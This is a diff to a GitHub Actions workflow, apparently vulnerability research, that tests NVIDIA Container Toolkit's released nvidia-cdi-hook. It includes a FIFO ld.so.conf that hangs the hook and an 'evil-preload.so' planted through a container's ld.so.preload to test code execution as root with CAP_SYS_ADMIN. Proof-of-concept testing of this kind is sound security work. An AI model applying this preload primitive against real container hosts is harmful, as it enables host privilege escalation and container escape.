@@ -11,17 +11,16 @@ permissions:
 jobs:
   research:
     runs-on: ubuntu-latest
-    timeout-minutes: 20
+    timeout-minutes: 15
     steps:
       - name: Prepare tools
         shell: bash
         run: |
           set -Eeuo pipefail
           sudo apt-get update -qq
-          sudo apt-get install -y -qq file binutils gcc
+          sudo apt-get install -y -qq file binutils gcc util-linux
 
       - name: Download and verify released NVIDIA package
-        id: package
         shell: bash
         run: |
           set -Eeuo pipefail
@@ -34,170 +33,127 @@ jobs:
           tar -xzf /tmp/nct-v1.20.2.tar.gz -C /tmp/nct-dist
           DEB="$(find /tmp/nct-dist -type f -path '*/ubuntu18.04/amd64/nvidia-container-toolkit-base_*.deb' -print -quit)"
           test -n "$DEB"
-          echo "RELEASE_DEB=$DEB"
           dpkg-deb --extract "$DEB" /tmp/nct-root
           HOOK="$(find /tmp/nct-root -type f -name nvidia-cdi-hook -perm /111 -print -quit)"
           test -n "$HOOK"
           echo "HOOK=$HOOK" >> "$GITHUB_ENV"
-          echo "=== released hook identity ==="
+          echo '=== released hook identity ==='
           sha256sum "$HOOK"
           file "$HOOK"
           "$HOOK" --version
-          go version -m "$HOOK"
-
-      - name: Probe default ldconfig linkage across common NVIDIA hosts
-        shell: bash
-        run: |
-          set -Eeuo pipefail
-          rm -rf /tmp/ldconfig-probes
-          mkdir -p /tmp/ldconfig-probes
-          images=(
-            ubuntu:24.04
-            debian:13
-            fedora:43
-            rockylinux:9
-            opensuse/leap:15.6
-            amazonlinux:2023
-            archlinux:latest
-          )
-          paths=(
-            /sbin/ldconfig
-            /usr/sbin/ldconfig
-            /sbin/ldconfig.real
-            /usr/sbin/ldconfig.real
-            /usr/lib/x86_64-linux-gnu/glibc/ldconfig.real
-          )
-          for image in "${images[@]}"; do
-            echo "=== IMAGE $image ==="
-            safe="$(printf '%s' "$image" | tr '/:' '__')"
-            if ! docker pull "$image"; then
-              echo "PULL_FAILED $image"
-              continue
-            fi
-            cid="$(docker create "$image")"
-            found=0
-            for p in "${paths[@]}"; do
-              out="/tmp/ldconfig-probes/${safe}-$(printf '%s' "$p" | tr '/' '_')"
-              if docker cp "$cid:$p" "$out" 2>/dev/null; then
-                found=1
-                echo "PATH=$p"
-                sha256sum "$out"
-                file "$out"
-                if [[ "$(head -c4 "$out" | od -An -tx1 | tr -d ' \n')" == "7f454c46" ]]; then
-                  if readelf -l "$out" | grep -F 'Requesting program interpreter'; then
-                    echo "LINKAGE=DYNAMIC"
-                  else
-                    echo "LINKAGE=NO_PT_INTERP"
-                  fi
-                else
-                  echo "NON_ELF_CONTENT_BEGIN"
-                  sed -n '1,20p' "$out" || true
-                  echo "NON_ELF_CONTENT_END"
-                fi
+          go version -m "$HOOK" | sed -n '1,8p'
+          echo '=== host ldconfig identity ==='
+          for p in /sbin/ldconfig /sbin/ldconfig.real /usr/sbin/ldconfig /usr/sbin/ldconfig.real; do
+            if [[ -e "$p" ]]; then
+              printf 'PATH=%s\n' "$p"
+              file "$p"
+              sha256sum "$p"
+              if [[ "$(head -c4 "$p" | od -An -tx1 | tr -d ' \n')" == '7f454c46' ]]; then
+                readelf -l "$p" | grep -F 'Requesting program interpreter' || echo 'LINKAGE=NO_PT_INTERP'
               fi
-            done
-            docker rm -f "$cid" >/dev/null
-            if [[ "$found" -eq 0 ]]; then
-              echo "LDCONFIG_NOT_PRESENT"
             fi
           done
 
-      - name: Test blocking ld.so.conf against released hook
+      - name: Run isolated released-binary probes
         shell: bash
         run: |
           set -Eeuo pipefail
-          ROOT=/mnt/nct-v1202-fifo-root
-          sudo rm -rf "$ROOT"
-          sudo mkdir -p "$ROOT"
-          sudo mount -t tmpfs -o size=64m,nosuid,nodev tmpfs "$ROOT"
-          cleanup() {
-            sudo umount -l "$ROOT" 2>/dev/null || true
-          }
-          trap cleanup EXIT
-          sudo mkdir -p "$ROOT"/{etc,proc,sys}
-          sudo mkfifo "$ROOT/etc/ld.so.conf"
-          cat >/tmp/state-fifo.json <<EOF
-          {"ociVersion":"1.0.2","id":"nct-fifo","status":"creating","pid":0,"bundle":"/tmp","root":"$ROOT"}
-          EOF
 
+          private_hook() {
+            local limit="$1"
+            shift
+            sudo timeout --kill-after=1s "$limit" \
+              unshare --mount --pid --fork --kill-child=SIGKILL \
+              bash -c 'set -Eeuo pipefail; mount --make-rprivate /; exec "$@"' _ \
+              "$@"
+          }
+
+          prepare_root() {
+            local root="$1"
+            sudo rm -rf "$root"
+            sudo mkdir -p "$root"
+            sudo mount -t tmpfs -o size=64m,nosuid,nodev tmpfs "$root"
+            sudo mkdir -p "$root"/{etc,proc,sys}
+          }
+
+          cleanup_root() {
+            local root="$1"
+            sudo umount -l "$root" 2>/dev/null || true
+            sudo rm -rf "$root" 2>/dev/null || true
+          }
+
+          overall=0
+          HOST_LDCONFIG=/sbin/ldconfig.real
+          if [[ ! -x "$HOST_LDCONFIG" ]]; then
+            HOST_LDCONFIG=/sbin/ldconfig
+          fi
+          echo "HOST_LDCONFIG=$HOST_LDCONFIG"
+
+          echo '=== FIFO hypothesis ==='
+          FIFO_ROOT=/mnt/nct-v1202-fifo-root
+          prepare_root "$FIFO_ROOT"
+          sudo mkfifo "$FIFO_ROOT/etc/ld.so.conf"
+          cat >/tmp/state-fifo.json <<EOF
+          {"ociVersion":"1.0.2","id":"nct-fifo","status":"creating","pid":0,"bundle":"/tmp","root":"$FIFO_ROOT"}
+          EOF
           set +e
-          sudo timeout --kill-after=1s 5s "$HOOK" update-ldcache \
-            --ldconfig-path /sbin/ldconfig \
+          private_hook 5s "$HOOK" update-ldcache \
+            --ldconfig-path "$HOST_LDCONFIG" \
             --container-spec /tmp/state-fifo.json \
             >/tmp/fifo.stdout 2>/tmp/fifo.stderr
-          rc=$?
+          fifo_rc=$?
           set -e
-          echo "FIFO_EXIT_CODE=$rc"
-          echo '=== stdout ==='
+          echo "FIFO_EXIT_CODE=$fifo_rc"
           cat /tmp/fifo.stdout || true
-          echo '=== stderr ==='
           cat /tmp/fifo.stderr || true
-          if [[ "$rc" -ne 124 && "$rc" -ne 137 ]]; then
-            echo 'Released hook did not block as hypothesized' >&2
-            exit 1
+          if [[ "$fifo_rc" -eq 124 || "$fifo_rc" -eq 137 ]]; then
+            echo 'FIFO_BLOCKING_OF_RELEASED_HOOK=CONFIRMED'
+          else
+            echo 'FIFO_BLOCKING_OF_RELEASED_HOOK=NOT_CONFIRMED'
+            overall=1
           fi
-          echo 'FIFO_BLOCKING_OF_RELEASED_HOOK=CONFIRMED'
+          cleanup_root "$FIFO_ROOT"
 
-      - name: Control regular ld.so.conf completes
-        shell: bash
-        run: |
-          set -Eeuo pipefail
-          ROOT=/mnt/nct-v1202-control-root
-          sudo rm -rf "$ROOT"
-          sudo mkdir -p "$ROOT"
-          sudo mount -t tmpfs -o size=64m,nosuid,nodev tmpfs "$ROOT"
-          cleanup() {
-            sudo umount -l "$ROOT" 2>/dev/null || true
-          }
-          trap cleanup EXIT
-          sudo mkdir -p "$ROOT"/{etc,proc,sys}
-          printf '%s\n' '# regular control' | sudo tee "$ROOT/etc/ld.so.conf" >/dev/null
+          echo '=== regular-file control ==='
+          CONTROL_ROOT=/mnt/nct-v1202-control-root
+          prepare_root "$CONTROL_ROOT"
+          printf '%s\n' '# regular control' | sudo tee "$CONTROL_ROOT/etc/ld.so.conf" >/dev/null
           cat >/tmp/state-control.json <<EOF
-          {"ociVersion":"1.0.2","id":"nct-control","status":"creating","pid":0,"bundle":"/tmp","root":"$ROOT"}
+          {"ociVersion":"1.0.2","id":"nct-control","status":"creating","pid":0,"bundle":"/tmp","root":"$CONTROL_ROOT"}
           EOF
           set +e
-          sudo timeout --kill-after=1s 10s "$HOOK" update-ldcache \
-            --ldconfig-path /sbin/ldconfig \
+          private_hook 10s "$HOOK" update-ldcache \
+            --ldconfig-path "$HOST_LDCONFIG" \
             --container-spec /tmp/state-control.json \
             >/tmp/control.stdout 2>/tmp/control.stderr
-          rc=$?
+          control_rc=$?
           set -e
-          echo "CONTROL_EXIT_CODE=$rc"
-          echo '=== stdout ==='
+          echo "CONTROL_EXIT_CODE=$control_rc"
           cat /tmp/control.stdout || true
-          echo '=== stderr ==='
           cat /tmp/control.stderr || true
-          test "$rc" -eq 0
-          echo 'REGULAR_CONFIG_COMPLETION=CONFIRMED'
+          if [[ "$control_rc" -eq 0 ]]; then
+            echo 'REGULAR_CONFIG_COMPLETION=CONFIRMED'
+          else
+            echo 'REGULAR_CONFIG_COMPLETION=NOT_CONFIRMED'
+            overall=1
+          fi
+          cleanup_root "$CONTROL_ROOT"
 
-      - name: Execute container-controlled preload through dynamic ldconfig primitive
-        continue-on-error: true
-        shell: bash
-        run: |
-          set -Eeuo pipefail
-          ROOT=/mnt/nct-v1202-dynamic-root
-          sudo rm -rf "$ROOT"
-          sudo mkdir -p "$ROOT"
-          sudo mount -t tmpfs -o size=64m,nosuid,nodev tmpfs "$ROOT"
-          cleanup() {
-            sudo umount -l "$ROOT" 2>/dev/null || true
-          }
-          trap cleanup EXIT
-          sudo mkdir -p "$ROOT"/{etc,proc,sys,cap-mount}
-
+          echo '=== dynamic-ldconfig primitive (non-default control) ==='
+          DYNAMIC_ROOT=/mnt/nct-v1202-dynamic-root
+          prepare_root "$DYNAMIC_ROOT"
+          sudo mkdir -p "$DYNAMIC_ROOT/cap-mount"
           cat >/tmp/dynamic-ldconfig.c <<'EOF'
           int main(void) { return 0; }
           EOF
           gcc -O2 -o /tmp/dynamic-ldconfig /tmp/dynamic-ldconfig.c
-
           interp="$(readelf -l /tmp/dynamic-ldconfig | sed -n 's/.*Requesting program interpreter: \(.*\)]/\1/p')"
           test -n "$interp"
-          sudo install -D -m 0755 "$(readlink -f "$interp")" "$ROOT$interp"
+          sudo install -D -m 0755 "$(readlink -f "$interp")" "$DYNAMIC_ROOT$interp"
           while IFS= read -r dep; do
             test -n "$dep" || continue
-            sudo install -D -m 0755 "$(readlink -f "$dep")" "$ROOT$dep"
+            sudo install -D -m 0755 "$(readlink -f "$dep")" "$DYNAMIC_ROOT$dep"
           done < <(ldd /tmp/dynamic-ldconfig | awk '/=> \/.*\(/ {print $3} /^\/.+ \(/ {print $1}')
-
           cat >/tmp/preload.c <<'EOF'
           #define _GNU_SOURCE
           #include <errno.h>
@@ -219,23 +175,33 @@ jobs:
           }
           EOF
           gcc -shared -fPIC -O2 -o /tmp/evil-preload.so /tmp/preload.c
-          sudo install -m 0755 /tmp/evil-preload.so "$ROOT/evil-preload.so"
-          printf '%s\n' /evil-preload.so | sudo tee "$ROOT/etc/ld.so.preload" >/dev/null
-          printf '%s\n' '# controlled regular file' | sudo tee "$ROOT/etc/ld.so.conf" >/dev/null
+          sudo install -m 0755 /tmp/evil-preload.so "$DYNAMIC_ROOT/evil-preload.so"
+          printf '%s\n' /evil-preload.so | sudo tee "$DYNAMIC_ROOT/etc/ld.so.preload" >/dev/null
+          printf '%s\n' '# controlled regular file' | sudo tee "$DYNAMIC_ROOT/etc/ld.so.conf" >/dev/null
           cat >/tmp/state-dynamic.json <<EOF
-          {"ociVersion":"1.0.2","id":"nct-dynamic","status":"creating","pid":0,"bundle":"/tmp","root":"$ROOT"}
+          {"ociVersion":"1.0.2","id":"nct-dynamic","status":"creating","pid":0,"bundle":"/tmp","root":"$DYNAMIC_ROOT"}
           EOF
-
-          echo '=== dynamic primitive input ==='
-          file /tmp/dynamic-ldconfig
-          readelf -l /tmp/dynamic-ldconfig | grep -F 'Requesting program interpreter'
-          sudo "$HOOK" update-ldcache \
+          set +e
+          private_hook 10s "$HOOK" update-ldcache \
             --ldconfig-path /tmp/dynamic-ldconfig \
-            --container-spec /tmp/state-dynamic.json
+            --container-spec /tmp/state-dynamic.json \
+            >/tmp/dynamic.stdout 2>/tmp/dynamic.stderr
+          dynamic_rc=$?
+          set -e
+          echo "DYNAMIC_EXIT_CODE=$dynamic_rc"
+          cat /tmp/dynamic.stdout || true
+          cat /tmp/dynamic.stderr || true
+          if sudo test -f "$DYNAMIC_ROOT/preload-canary"; then
+            sudo cat "$DYNAMIC_ROOT/preload-canary"
+            if sudo grep -q '^uid=0 euid=0 ' "$DYNAMIC_ROOT/preload-canary" && \
+               sudo grep -q 'mount_rc=0' "$DYNAMIC_ROOT/preload-canary"; then
+              echo 'DYNAMIC_PRELOAD_EXECUTION_WITH_CAP_SYS_ADMIN=CONFIRMED'
+            else
+              echo 'DYNAMIC_PRELOAD_EXECUTION_WITH_CAP_SYS_ADMIN=NOT_CONFIRMED'
+            fi
+          else
+            echo 'DYNAMIC_PRELOAD_EXECUTION=NOT_CONFIRMED'
+          fi
+          cleanup_root "$DYNAMIC_ROOT"
 
-          echo '=== dynamic primitive observed result ==='
-          sudo test -f "$ROOT/preload-canary"
-          sudo cat "$ROOT/preload-canary"
-          sudo grep -q '^uid=0 euid=0 ' "$ROOT/preload-canary"
-          sudo grep -q 'mount_rc=0' "$ROOT/preload-canary"
-          echo 'DYNAMIC_PRELOAD_EXECUTION_WITH_CAP_SYS_ADMIN=CONFIRMED'
+          exit "$overall"
